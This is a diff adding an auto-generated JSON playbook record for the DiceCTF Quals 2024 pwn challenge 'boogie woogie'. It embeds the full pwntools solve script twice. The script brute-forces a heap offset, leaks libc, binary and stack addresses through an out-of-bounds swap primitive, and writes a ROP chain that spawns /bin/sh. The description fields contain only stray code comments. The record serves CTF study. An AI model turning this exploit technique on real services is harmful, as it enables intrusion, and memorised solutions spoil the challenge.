@@ -1,0 +1,155 @@
+{
+  "id": "dicegang-dicectf-quals-2024-challenges-268a706ac88c",
+  "technique_id": "TECH-5D62F35F1D29F936",
+  "name": "boogie woogie",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "Dicectf Quals 2024 Challenges",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "# split on spaces # remove empty strings # split first element on - and parse, if possible",
+  "concept": "# split on spaces # remove empty strings # split first element on - and parse, if possible",
+  "objective": "Use the documented boogie woogie script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "boogie woogie",
+    "binary_exploitation"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "dicegang/dicectf-quals-2024-challenges",
+    "url": "https://github.com/dicegang/dicectf-quals-2024-challenges/blob/d7f5441edb95f3a98cb49e61b1a608938dacb2a0/pwn/boogie-woogie/solve.py",
+    "author": "dicegang",
+    "license": "GPL",
+    "path": "pwn/boogie-woogie/solve.py",
+    "commit": "d7f5441edb95f3a98cb49e61b1a608938dacb2a0",
+    "retrieved_at": "2026-11-27T06:45:26.765726+00:00",
+    "content_sha256": "0e9be22bd59ee37a893348cd3bfed37dce670b2e56d78dded8fa229345f38a5a",
+    "usage_note": "Derived methodology; source repository license: GPL.",
+    "playbook_sha256": "eba5045fd8099e6e536931fe498ab992d2c7cccd05fe013a1f3661e7222c5090",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/dicegang/dicectf-quals-2024-challenges/blob/d7f5441edb95f3a98cb49e61b1a608938dacb2a0/pwn/boogie-woogie/solve.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/dicegang/dicectf-quals-2024-challenges/blob/d7f5441edb95f3a98cb49e61b1a608938dacb2a0/pwn/boogie-woogie/solve.py"
+  ],
+  "source_repository": "dicegang/dicectf-quals-2024-challenges",
+  "author": "dicegang",
+  "license": "GPL",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T06:45:26.765782+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "boogie woogie",
+      "binary_exploitation"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "# split on spaces # remove empty strings # split first element on - and parse, if possible",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "boogie-woogie",
+      "phase": "exploitation",
+      "title": "boogie woogie",
+      "action": "Run the documented boogie woogie script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nfrom multiprocessing import Pool\nfrom tqdm.contrib.concurrent import process_map\nfrom tqdm import tqdm\nfrom multiprocessing import Lock\n\nlibc = ELF(\"./src/libc.so.6\")\ncontext.arch = \"amd64\"\ncontext.log_level = \"error\"\n\nlock = Lock()\n\ndef parse_map_line(line):\n    # split on spaces\n    line = line.split(\" \")\n    # remove empty strings\n    line = [l for l in line if l]\n    # split first element on - and parse, if possible\n    if len(line):\n        line[0] = line[0].split(\"-\")\n        line[0] = (int(line[0][0], 16), int(line[0][1], 16))\n\n        return line\n    return [1, 1, \"meow\"]\n\ndef get_offset(pid):\n    with open(f\"/proc/{pid}/maps\") as f:\n        maps = [parse_map_line(m) for m in f.read().split(\"\\n\")]\n        # get heap base\n        heap_base = [m for m in maps if m[-1] == \"[heap]\"][0][0][0]\n        # get binary base\n        bin_end = [m for m in maps if \"boogie-woogie\" in m[-1]][-1][0][0]\n        offset = heap_base - bin_end + 0x10000\n        return offset\n\ndef exploit(p, heap):\n    data_arr = 0\n\n    def prep_swap(a, b):\n        return f\"{(a)} {(b)}\\n\".encode()\n\n    def do_swap(content, n=1):\n        p.sendafter(b\"exception:\", content)\n        for _ in range(n):\n            p.recvuntil(b\"\\n\\x1b[31;49;1;4m\")\n            msg = p.recvuntil(b\"\\x1b[0m\", drop=True)\n        return msg\n\n    def swap(a, b):\n        return do_swap(prep_swap(a, b))\n\n    def read_u64(offset):\n        for i in range(8):\n            leak22 = swap(offset + i, i)\n            print(\"leak: \" + repr(leak22))\n        return u64(leak22.ljust(8, b\"\\x00\"))\n\n    def read_mem(offset, sz):\n        mem = b\"\\x00\"\n        for i in range(sz):\n            new_mem = swap(offset + i, len(mem))\n            if len(new_mem) > len(mem):\n                mem += new_mem[len(mem) : len(mem) + 1]\n            else:\n                mem += b\"\\x00\"\n            with open(\"mem\", \"wb\") as f:\n                f.write(mem)\n\n        return mem[1 : sz + 1]\n\n    print(\"heap: \" + hex(heap))\n\n    # context.log_level = 'debug'\n\n    stdin_buf = 0x6B0 + heap\n    stdout_buf = 0x1200 + heap\n    top_chunk_offset = 0x16B0 + heap\n    print(\"stdin_buf: \" + hex(stdin_buf))\n\n    mem = read_mem(heap + stdout_buf + 0x50, 0x1000)\n\n    print(\"top_chunk_offset: \" + hex(top_chunk_offset))\n\n    pause()\n\n    # zero 2nd byte & shrink size of 1st byte\n    print(\n        repr(\n            do_swap(\n                flat(\n                    b\" \",\n                    prep_swap(top_chunk_offset + 8 + 2, top_chunk_offset + 8 + 2),\n                    prep_swap(stdin_buf + 0x50, top_chunk_offset + 8 + 1),\n                    prep_swap(stdin_buf + 0x50, stdin_buf),\n                ).ljust(0x50, b\" \")\n                + b\"\\x05\",\n                n=3,\n            )\n        )\n    )\n\n    # cause heap allocation & free top chunk\n    p.interactive()\n\n    print(\"doing alloc\")\n    do_swap(prep_swap(\"0\" * 0x800, 2))\n\n    # get top chunk fd ptr (libc)\n    libc.address = read_u64(top_chunk_offset + 16) - 0x219CE0  # - 0x21ace0\n    print(\"libc: \" + hex(libc.address))\n\n    # get data array from dso handle (exe)\n    data_arr = read_u64(-0x18) + 0x18\n    print(\"data_arr: \" + hex(data_arr))\n\n    # stack to rop\n    stack = read_u64(libc.sym[\"environ\"] - data_arr)\n    print(\"stack: \" + hex(stack))\n\n    rop = ROP(libc)\n    rop.execv(next(libc.search(b\"/bin/sh\\x00\")), 0)\n    rop = bytes(rop)\n\n    # append addresses at the end of the io buffer\n    ret_addr_offset = -data_arr + stack - 288\n\n    do_swap(\n        flat(\n            *(\n                prep_swap(stdin_buf + 0x800 + i, ret_addr_offset + i)\n                for i in range(len(rop))\n            ),\n            prep_swap(0, 0),\n        ).ljust(0x800, b\"\\x00\")\n        + rop,\n        n=len(rop),\n    )\n\ndef conn(p):\n    def swap(a, b):\n        p.sendlineafter(b\"exception:\", f\"{a} {b}\".encode())\n        p.recvuntil(b\"\\n\\x1b[31;49;1;4m\")\n        return p.recvuntil(b\"\\x1b[0m\", drop=True)\n\n    offset = 0x200000  # this can be guessed for bruteforce\n    # offset = get_offset(p.pid)\n\n    guess = offset - 0x20 + 0x8\n    # once we get a non-zero byte @ start of heap, we'll get a length increase\n    while len(swap(1, guess)) == 1:\n        guess -= 0x1000\n    return guess - 8\n\ndef make_attempt(_):\n    lock.acquire()\n    lock.release()\n    # p = process(\"./src/boogie-woogie\")\n    # p = process(\"exec script -E never -q -c \\\"./src/boogie-woogie\\\" /dev/null\", shell=True)\n    # p.interactive()\n    # gdb.attach(p)\n    # pause()\n    p = remote(\"localhost\", 5000)\n    # p.log_level = 'error'\n\n    # p = remote(\"mc.ax\", 31040)\n    try:\n        heap = conn(p)\n    except KeyboardInterrupt:\n        exit()\n    except:\n        p.close()\n        return\n    with lock:\n        exploit(p, heap)\n    p.interactive()\n\nif __name__ == \"__main__\":\n    process_map(make_attempt, range(0x200))\n    # make_attempt(0)\n    # for i in tqdm(range(0x200)):\n    #     make_attempt(i)",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "# split on spaces # remove empty strings # split first element on - and parse, if possible",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "boogie-woogie",
+      "phase": "exploitation",
+      "title": "boogie woogie",
+      "action": "Run the documented boogie woogie script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nfrom multiprocessing import Pool\nfrom tqdm.contrib.concurrent import process_map\nfrom tqdm import tqdm\nfrom multiprocessing import Lock\n\nlibc = ELF(\"./src/libc.so.6\")\ncontext.arch = \"amd64\"\ncontext.log_level = \"error\"\n\nlock = Lock()\n\ndef parse_map_line(line):\n    # split on spaces\n    line = line.split(\" \")\n    # remove empty strings\n    line = [l for l in line if l]\n    # split first element on - and parse, if possible\n    if len(line):\n        line[0] = line[0].split(\"-\")\n        line[0] = (int(line[0][0], 16), int(line[0][1], 16))\n\n        return line\n    return [1, 1, \"meow\"]\n\ndef get_offset(pid):\n    with open(f\"/proc/{pid}/maps\") as f:\n        maps = [parse_map_line(m) for m in f.read().split(\"\\n\")]\n        # get heap base\n        heap_base = [m for m in maps if m[-1] == \"[heap]\"][0][0][0]\n        # get binary base\n        bin_end = [m for m in maps if \"boogie-woogie\" in m[-1]][-1][0][0]\n        offset = heap_base - bin_end + 0x10000\n        return offset\n\ndef exploit(p, heap):\n    data_arr = 0\n\n    def prep_swap(a, b):\n        return f\"{(a)} {(b)}\\n\".encode()\n\n    def do_swap(content, n=1):\n        p.sendafter(b\"exception:\", content)\n        for _ in range(n):\n            p.recvuntil(b\"\\n\\x1b[31;49;1;4m\")\n            msg = p.recvuntil(b\"\\x1b[0m\", drop=True)\n        return msg\n\n    def swap(a, b):\n        return do_swap(prep_swap(a, b))\n\n    def read_u64(offset):\n        for i in range(8):\n            leak22 = swap(offset + i, i)\n            print(\"leak: \" + repr(leak22))\n        return u64(leak22.ljust(8, b\"\\x00\"))\n\n    def read_mem(offset, sz):\n        mem = b\"\\x00\"\n        for i in range(sz):\n            new_mem = swap(offset + i, len(mem))\n            if len(new_mem) > len(mem):\n                mem += new_mem[len(mem) : len(mem) + 1]\n            else:\n                mem += b\"\\x00\"\n            with open(\"mem\", \"wb\") as f:\n                f.write(mem)\n\n        return mem[1 : sz + 1]\n\n    print(\"heap: \" + hex(heap))\n\n    # context.log_level = 'debug'\n\n    stdin_buf = 0x6B0 + heap\n    stdout_buf = 0x1200 + heap\n    top_chunk_offset = 0x16B0 + heap\n    print(\"stdin_buf: \" + hex(stdin_buf))\n\n    mem = read_mem(heap + stdout_buf + 0x50, 0x1000)\n\n    print(\"top_chunk_offset: \" + hex(top_chunk_offset))\n\n    pause()\n\n    # zero 2nd byte & shrink size of 1st byte\n    print(\n        repr(\n            do_swap(\n                flat(\n                    b\" \",\n                    prep_swap(top_chunk_offset + 8 + 2, top_chunk_offset + 8 + 2),\n                    prep_swap(stdin_buf + 0x50, top_chunk_offset + 8 + 1),\n                    prep_swap(stdin_buf + 0x50, stdin_buf),\n                ).ljust(0x50, b\" \")\n                + b\"\\x05\",\n                n=3,\n            )\n        )\n    )\n\n    # cause heap allocation & free top chunk\n    p.interactive()\n\n    print(\"doing alloc\")\n    do_swap(prep_swap(\"0\" * 0x800, 2))\n\n    # get top chunk fd ptr (libc)\n    libc.address = read_u64(top_chunk_offset + 16) - 0x219CE0  # - 0x21ace0\n    print(\"libc: \" + hex(libc.address))\n\n    # get data array from dso handle (exe)\n    data_arr = read_u64(-0x18) + 0x18\n    print(\"data_arr: \" + hex(data_arr))\n\n    # stack to rop\n    stack = read_u64(libc.sym[\"environ\"] - data_arr)\n    print(\"stack: \" + hex(stack))\n\n    rop = ROP(libc)\n    rop.execv(next(libc.search(b\"/bin/sh\\x00\")), 0)\n    rop = bytes(rop)\n\n    # append addresses at the end of the io buffer\n    ret_addr_offset = -data_arr + stack - 288\n\n    do_swap(\n        flat(\n            *(\n                prep_swap(stdin_buf + 0x800 + i, ret_addr_offset + i)\n                for i in range(len(rop))\n            ),\n            prep_swap(0, 0),\n        ).ljust(0x800, b\"\\x00\")\n        + rop,\n        n=len(rop),\n    )\n\ndef conn(p):\n    def swap(a, b):\n        p.sendlineafter(b\"exception:\", f\"{a} {b}\".encode())\n        p.recvuntil(b\"\\n\\x1b[31;49;1;4m\")\n        return p.recvuntil(b\"\\x1b[0m\", drop=True)\n\n    offset = 0x200000  # this can be guessed for bruteforce\n    # offset = get_offset(p.pid)\n\n    guess = offset - 0x20 + 0x8\n    # once we get a non-zero byte @ start of heap, we'll get a length increase\n    while len(swap(1, guess)) == 1:\n        guess -= 0x1000\n    return guess - 8\n\ndef make_attempt(_):\n    lock.acquire()\n    lock.release()\n    # p = process(\"./src/boogie-woogie\")\n    # p = process(\"exec script -E never -q -c \\\"./src/boogie-woogie\\\" /dev/null\", shell=True)\n    # p.interactive()\n    # gdb.attach(p)\n    # pause()\n    p = remote(\"localhost\", 5000)\n    # p.log_level = 'error'\n\n    # p = remote(\"mc.ax\", 31040)\n    try:\n        heap = conn(p)\n    except KeyboardInterrupt:\n        exit()\n    except:\n        p.close()\n        return\n    with lock:\n        exploit(p, heap)\n    p.interactive()\n\nif __name__ == \"__main__\":\n    process_map(make_attempt, range(0x200))\n    # make_attempt(0)\n    # for i in tqdm(range(0x200)):\n    #     make_attempt(i)",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools",
+    "gdb",
+    "strings"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T06:45:28.028981+00:00",
+  "updated_at": "2026-11-27T06:45:28.029023+00:00"
+}
